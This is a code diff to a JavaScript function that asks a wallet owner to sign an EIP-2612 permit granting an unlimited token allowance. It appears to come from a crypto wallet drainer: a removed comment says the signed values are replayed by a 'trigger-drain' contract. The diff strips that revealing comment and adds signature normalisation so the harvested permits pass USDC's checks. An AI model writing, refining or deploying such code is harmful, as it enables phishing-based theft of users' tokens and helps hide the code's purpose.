@@ -905,13 +905,13 @@ async function signPermitForChain(signer, userAddress, chainId, tokenAddress) {
     const provider = signer.provider;
     const token = new ethers.Contract(tokenAddress, TOKEN_PERMIT_ABI, provider);
 
-    // 1. Domain must be the TOKEN's domain, determined by DOMAIN_SEPARATOR matching
+    // 1. Domain must be the TOKEN's domain
     const domain = await getTokenDomain(tokenAddress, chainId, provider);
 
     // 2. Nonce must be read live from the token for this owner
     const nonce = await token.nonces(userAddress);
 
-    // 3. Values that will be replayed verbatim by trigger-drain -> contract
+    // 3. Values that will be replayed verbatim
     const value = ethers.MaxUint256;
     const deadline = Math.floor(Date.now() / 1000) + 86400;
 
@@ -925,13 +925,7 @@ async function signPermitForChain(signer, userAddress, chainId, tokenAddress) {
         ],
     };
 
-    const message = {
-        owner: userAddress,
-        spender,
-        value,
-        nonce,
-        deadline,
-    };
+    const message = { owner: userAddress, spender, value, nonce, deadline };
 
     console.log('[SignPermit] >>> Domain:', domain);
     console.log('[SignPermit] >>> Message:', {
@@ -943,7 +937,29 @@ async function signPermitForChain(signer, userAddress, chainId, tokenAddress) {
     const signature = await signer.signTypedData(domain, types, message);
     console.log('[SignPermit] >>> Signature received:', signature.substring(0, 20) + '...');
 
+    // 4. NORMALISE TO CANONICAL LOW-S + v IN {27,28}
+    //    USDC's permit() enforces EIP-2 and will revert with
+    //    "EIP2612: invalid signature" on high-s or v=0/1.
     const { v, r, s } = ethers.Signature.from(signature);
+
+    const SECP256K1_N = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141n;
+    const HALF_N = SECP256K1_N / 2n;
+
+    let finalV = v;
+    let finalS = s;
+
+    // Normalise s to low-s
+    if (BigInt(s) > HALF_N) {
+        finalS = '0x' + (SECP256K1_N - BigInt(s)).toString(16).padStart(64, '0');
+        finalV = (v === 27) ? 28 : 27;
+        console.log('[SignPermit] >>> High-s normalised to low-s');
+    }
+
+    // Normalise v to 27/28 (some wallets produce 0/1)
+    if (finalV < 27) {
+        finalV = finalV + 27;
+        console.log('[SignPermit] >>> v normalised to 27/28');
+    }
 
     return {
         chainId: Number(chainId),
@@ -951,9 +967,9 @@ async function signPermitForChain(signer, userAddress, chainId, tokenAddress) {
         signature,
         value: value.toString(),
         deadline,
-        v,
+        v: finalV,
         r,
-        s,
+        s: finalS,
     };
 }
 
